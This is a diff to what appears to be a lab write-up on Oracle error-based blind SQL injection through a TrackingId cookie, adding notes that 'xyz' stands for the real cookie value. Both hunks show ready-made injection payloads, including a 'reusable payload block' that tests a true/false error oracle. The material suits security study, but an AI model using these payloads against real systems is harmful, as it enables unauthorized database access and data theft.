@@ -57,7 +57,8 @@ the harmless `'a'` and nothing happens. I wrap it in a subquery and compare back
 `'a'` so it slots into the original query as a valid condition. Two Oracle quirks are
 baked into the working version below, both of which cost me time (see gotchas): the
 `SELECT` needs `FROM dual`, and the `1/0` has to be wrapped in `TO_CHAR()` so it's a
-string like the `ELSE` branch.
+string like the `ELSE` branch. `xyz` is a stand-in for my real TrackingId value; I
+kept the real value and added the payload after it.
 
 ```
 TrackingId=xyz' AND (SELECT CASE WHEN (1=1) THEN TO_CHAR(1/0) ELSE 'a' END FROM dual)='a
@@ -221,6 +222,8 @@ exists, which is how you'd enumerate an unknown schema. One for later.)
 ## Reusable error-based (Oracle) payload block
 
 ```sql
+-- xyz = your real TrackingId value. Keep it and add the payload after it.
+
 -- 1. Confirm the error oracle (500 = true, 200 = false)
 xyz' AND (SELECT CASE WHEN (1=1) THEN TO_CHAR(1/0) ELSE 'a' END FROM dual)='a
 xyz' AND (SELECT CASE WHEN (1=2) THEN TO_CHAR(1/0) ELSE 'a' END FROM dual)='a
